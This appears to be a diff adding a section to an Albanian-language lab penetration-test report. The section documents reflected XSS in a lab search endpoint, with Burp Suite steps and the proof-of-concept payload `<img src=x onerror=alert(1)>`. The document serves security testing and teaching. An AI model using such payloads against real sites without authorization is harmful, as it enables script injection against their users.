@@ -77,3 +77,15 @@
 
 ---
 
+## T10 — Reflected XSS
+- **OWASP / WSTG:** A03:2021 Injection (= A05:2025) / WSTG-INPV-01
+- **Hipoteza:** Input-i `q` konkatenohet në HTML pa `esc_html()` dhe reflektohet menjëherë në përgjigje (`Content-Type: text/html`).
+- **Endpoint:** `GET /?rest_route=/lab/v1/search&q=...` (pa login).
+- **Ndryshimi:** `q=test123` (baseline) → `q=test123<b>` (markues) → `q=<img src=x onerror=alert(1)>` (PoC).
+- **Rezultati i pritur (i sigurt):** tag-et e enkoduara (`&lt;b&gt;`).
+- **Hapat në Burp (≥5):**
+  1. **Repeater (baseline):** `q=test123` → `<h3>Results for: test123</h3>`, reflektuar si tekst normal. ![T10_01_baseline.png](images/T10_01_baseline.png)
+  2. **Decoder:** `<b>` → *Encode as URL* → `%3Cb%3E` (output → input i Repeater). *(veprim ndihmës — pa screenshot të veçantë)*
+  3. **Repeater (markuesi):** `q=test123%3Cb%3E` → `<h3>Results for: test123<b></h3>` — `<b>` **i papërpunuar**, pa enkodim. Thekso `q=`. ![T10_02_marker.png](images/T10_02_marker.png)
+  4. **Repeater (PoC):** `q=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E` → reflektohet i papërpunuar në trup (ekzekutimi dëshmohet te hapi 5). *(pa screenshot të veçantë)*
+  5. **Browser i brendshëm:** hap të njëjtën URL → doli **kutia alert "1"** ⇒ JavaScript ekzekutohet. ![T10_03_alert.png](images/T10_03_alert.png)
